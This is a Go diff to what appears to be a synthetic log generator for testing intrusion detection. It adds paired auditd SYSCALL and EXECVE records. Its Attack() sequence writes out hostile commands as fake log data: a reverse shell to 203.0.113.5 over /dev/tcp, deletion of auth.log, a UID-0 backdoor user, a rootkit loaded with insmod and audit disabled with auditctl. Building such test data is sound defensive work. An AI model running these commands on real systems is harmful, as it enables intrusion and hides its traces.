@@ -47,13 +47,16 @@ func journal(at time.Time, host, app, exe, msg string) Line {
 	return Line{"journald", string(b), at}
 }
 
-func execve(at time.Time, host string, args ...string) Line {
+// execve writes the two records the kernel makes when user starts a program.
+func execve(at time.Time, host, user string, args ...string) []Line {
 	var b strings.Builder
-	fmt.Fprintf(&b, "node=%s type=EXECVE msg=audit(%d.%03d:%d): argc=%d", host, at.Unix(), at.Nanosecond()/1e6, 1000+at.Unix()%9000, len(args))
+	id := fmt.Sprintf("msg=audit(%d.%03d:%d):", at.Unix(), at.Nanosecond()/1e6, 1000+at.Unix()%9000)
+	call := fmt.Sprintf("node=%s type=SYSCALL %s arch=c000003e syscall=59 success=yes exit=0 ppid=5100 pid=5121 auid=1001 uid=0 tty=pts0 exe=%q key=\"exec\"\x1dAUID=%q UID=\"root\"", host, id, args[0], user)
+	fmt.Fprintf(&b, "node=%s type=EXECVE %s argc=%d", host, id, len(args))
 	for i, a := range args {
 		fmt.Fprintf(&b, " a%d=%q", i, a)
 	}
-	return Line{"auditd", b.String(), at}
+	return []Line{{"auditd", call, at}, {"auditd", b.String(), at}}
 }
 
 func aws(at time.Time, service, name, kind, user, ip string, more map[string]any) Line {
@@ -100,7 +103,7 @@ func Benign(r *rand.Rand, at time.Time) Line {
 	case n < 86:
 		return syslog(at, host, "sudo", fmt.Sprintf(" %s : TTY=pts/0 ; PWD=/home/%s ; USER=root ; COMMAND=%s", user, user, pick(r, []string{"/usr/bin/systemctl restart nginx", "/usr/bin/apt update", "/usr/bin/tail /var/log/syslog", "/usr/bin/find /srv -name core"})))
 	case n < 88:
-		return execve(at, host, pick(r, [][]string{{"/usr/bin/ls", "-la", "/tmp/"}, {"modprobe", "overlay"}, {"/sbin/auditctl", "-l"}, {"/usr/bin/python3", "/srv/report.py"}})...)
+		return execve(at, host, user, pick(r, [][]string{{"/usr/bin/ls", "-la", "/tmp/"}, {"modprobe", "overlay"}, {"/sbin/auditctl", "-l"}, {"/usr/bin/python3", "/srv/report.py"}})...)[1] // rate limits can lose the other record
 	case n < 89:
 		return consoleLogin(at, "IAMUser", user, inside, "Success", "Yes")
 	case n < 90:
@@ -155,9 +158,11 @@ func Attack(r *rand.Rand, end time.Time) []Line {
 		syslog(step(10*time.Second), "web-1", "useradd[4190]", "new user: name=sysd, UID=0, GID=0, home=/root, shell=/bin/bash, from=/dev/pts/3"),
 		syslog(step(10*time.Second), "web-1", "sudo", "  backup : TTY=pts/3 ; PWD=/ ; USER=root ; COMMAND=/bin/bash -c bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
 		syslog(step(10*time.Second), "web-1", "sudo", "  backup : TTY=pts/3 ; PWD=/ ; USER=root ; COMMAND=/bin/rm -f /var/log/auth.log"),
-		execve(step(5*time.Second), "web-1", "/tmp/.x/linpeas", "-a"),
-		execve(step(5*time.Second), "web-1", "/sbin/insmod", "/root/.x/rk.ko"),
-		execve(step(5*time.Second), "web-1", "auditctl", "-e", "0"),
+	)
+	add(execve(step(5*time.Second), "web-1", "backup", "/tmp/.x/linpeas", "-a")...)
+	add(execve(step(5*time.Second), "web-1", "backup", "/sbin/insmod", "/root/.x/rk.ko")...)
+	add(execve(step(5*time.Second), "web-1", "backup", "auditctl", "-e", "0")...)
+	add(
 		journal(step(5*time.Second), "web-1", "sshd", "/usr/bin/logger", "Accepted publickey for ayse from 10.20.1.7 port 50122 ssh2"),
 		syslog(step(10*time.Second), "db-1", "sshd[991]", fmt.Sprintf("Accepted password for root from %s port 40200 ssh2", brute)),
 	)
